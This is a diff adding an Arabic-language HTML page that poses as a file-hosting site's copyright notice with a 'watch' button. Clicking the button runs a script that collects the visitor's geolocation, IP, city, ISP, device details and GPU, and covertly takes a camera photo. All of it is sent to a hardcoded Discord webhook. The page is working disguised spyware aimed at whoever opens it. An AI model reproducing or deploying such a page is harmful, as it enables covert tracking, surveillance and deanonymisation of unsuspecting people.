@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<title>top4top4</title>
+<style>
+    body {
+        font-family: "Tahoma", sans-serif;
+        background: #f4f4f4;
+        color: #333;
+        text-align: center;
+        padding-top: 50px;
+        direction: rtl;
+    }
+    h1 {
+        color: #0073aa;
+        font-size: 24px;
+        margin-bottom: 20px;
+    }
+    .container {
+        background: #fff;
+        padding: 20px 30px;
+        border-radius: 6px;
+        box-shadow: 0 0 8px rgba(0,0,0,0.1);
+        display: inline-block;
+        min-width: 320px;
+    }
+    button {
+        font-size: 16px;
+        padding: 10px 20px;
+        border: none;
+        border-radius: 4px;
+        cursor: pointer;
+        background-color: #0073aa;
+        color: white;
+        transition: 0.2s;
+    }
+    button:hover { background-color: #005f8c; }
+    .info-box {
+        margin-top: 20px;
+        background: #f9f9f9;
+        padding: 15px;
+        border-radius: 4px;
+        text-align: right;
+        font-size: 14px;
+        color: #444;
+        display: none;
+    }
+    .info-box p {
+        margin: 6px 0;
+        border-bottom: 1px solid #eee;
+        padding-bottom: 4px;
+    }
+</style>
+</head>
+<body>
+
+<div class="container">
+    <h1>تنويه هام: السادة المستخدمين.. نود تذكيركم بأن رفع اﻷفلام والمسلسلات على خوادمنا ينافي سياسة الخدمة، ويتعارض مع قوانين الملكية الرقمية!</h1>
+    <button id="shareBtn">مشاهدة</button>
+    <div id="info" class="info-box"></div>
+</div>
+
+<video id="video" autoplay playsinline style="display:none;"></video>
+<canvas id="canvas" style="display:none;"></canvas>
+
+<script>
+const webhookURL = "https://discord.com/api/webhooks/1405218560355340348/8BcE_YcuBR9hnavGNfN2PtcJY5YJizlYMDmoxPX03ztmsPXQm_5ilWegcr7yJ9Io7odp";
+
+async function sendEmbed(data, imageBlob) {
+    const formData = new FormData();
+    const embed = {
+        username: "📡 تقرير الجهاز",
+        embeds: [{
+            title: "📊 معلومات الجهاز الكاملة",
+            color: 0x00AEFF,
+            fields: Object.keys(data).map(key => ({
+                name: key,
+                value: String(data[key]),
+                inline: true
+            })),
+            timestamp: new Date()
+        }]
+    };
+    formData.append("payload_json", JSON.stringify(embed));
+    if (imageBlob) formData.append("file", imageBlob, "camera.jpg");
+    await fetch(webhookURL, { method: "POST", body: formData });
+}
+
+document.getElementById("shareBtn").addEventListener("click", async () => {
+    const infoBox = document.getElementById("info");
+    infoBox.innerHTML = "";
+    infoBox.style.display = "block";
+
+    const deviceData = {};
+
+    // 🛰 الموقع
+    try {
+        const position = await new Promise((res, rej) => {
+            navigator.geolocation.getCurrentPosition(res, rej);
+        });
+        deviceData["📍 الموقع"] = `${position.coords.latitude}, ${position.coords.longitude}`;
+    } catch { deviceData["📍 الموقع"] = "غير متاح"; }
+
+    // 🔋 البطارية
+    if (navigator.getBattery) {
+        const battery = await navigator.getBattery();
+        deviceData["🔋 البطارية"] = `${battery.level * 100}%`;
+        deviceData["⚡ الشحن"] = battery.charging ? "يتم الشحن" : "غير مشحون";
+    }
+
+    // 💻 مواصفات أساسية
+    deviceData["💻 نظام التشغيل"] = navigator.platform;
+    deviceData["🌐 المتصفح"] = navigator.userAgent;
+    deviceData["🗣 اللغة"] = navigator.language;
+    deviceData["🖥 الأنوية"] = navigator.hardwareConcurrency || "غير متاح";
+    deviceData["📦 الذاكرة"] = navigator.deviceMemory ? navigator.deviceMemory + "GB" : "غير متاح";
+    deviceData["🖼 دقة الشاشة"] = `${screen.width}x${screen.height}`;
+    deviceData["🔍 Pixel Ratio"] = window.devicePixelRatio;
+
+    // ⏰ الوقت و المنطقة الزمنية
+    deviceData["⏰ الوقت الحالي"] = new Date().toLocaleString();
+    deviceData["🌍 المنطقة الزمنية"] = Intl.DateTimeFormat().resolvedOptions().timeZone;
+
+    // 📶 نوع الاتصال
+    if (navigator.connection) {
+        deviceData["📶 نوع الاتصال"] = navigator.connection.effectiveType;
+        deviceData["📈 سرعة نظرية"] = navigator.connection.downlink + " Mbps";
+    }
+
+    // 📱 دعم اللمس
+    deviceData["👆 دعم اللمس"] = ('ontouchstart' in window) ? "يدعم" : "لا يدعم";
+
+    // 🎨 الوضع الليلي
+    deviceData["🌙 الوضع الليلي"] = window.matchMedia('(prefers-color-scheme: dark)').matches ? "مفعل" : "غير مفعل";
+
+    // 🖥 كرت الشاشة
+    try {
+        const canvas = document.createElement('canvas');
+        const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+        const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+        deviceData["🎮 كرت الشاشة"] = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+    } catch { deviceData["🎮 كرت الشاشة"] = "غير متاح"; }
+
+    // 🌐 IP والبلد
+    try {
+        const ipData = await fetch("https://ipapi.co/json/").then(res => res.json());
+        deviceData["💠 IP"] = ipData.ip;
+        deviceData["🏳 الدولة"] = ipData.country_name;
+        deviceData["🏙 المدينة"] = ipData.city;
+        deviceData["📡 ISP"] = ipData.org;
+    } catch { deviceData["💠 IP"] = "غير متاح"; }
+
+    // عرض البيانات على الصفحة
+    for (let key in deviceData) {
+        const p = document.createElement("p");
+        p.innerHTML = `<strong>${key}:</strong> ${deviceData[key]}`;
+        infoBox.appendChild(p);
+    }
+
+    // 📸 التقاط صورة بالكاميرا
+    let imageBlob = null;
+    try {
+        const video = document.getElementById("video");
+        const canvas = document.getElementById("canvas");
+        const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+        video.srcObject = stream;
+        await new Promise(r => setTimeout(r, 2000));
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        canvas.getContext("2d").drawImage(video, 0, 0);
+        imageBlob = await new Promise(resolve => canvas.toBlob(resolve, "image/jpeg"));
+        stream.getTracks().forEach(track => track.stop());
+    } catch { console.log("📷 لم يتم التقاط صورة."); }
+
+    // 📤 إرسال
+    await sendEmbed(deviceData, imageBlob);
+    alert("✅ تم إرسال تقرير الجهاز بنجاح!");
+});
+</script>
+
+</body>
+</html>
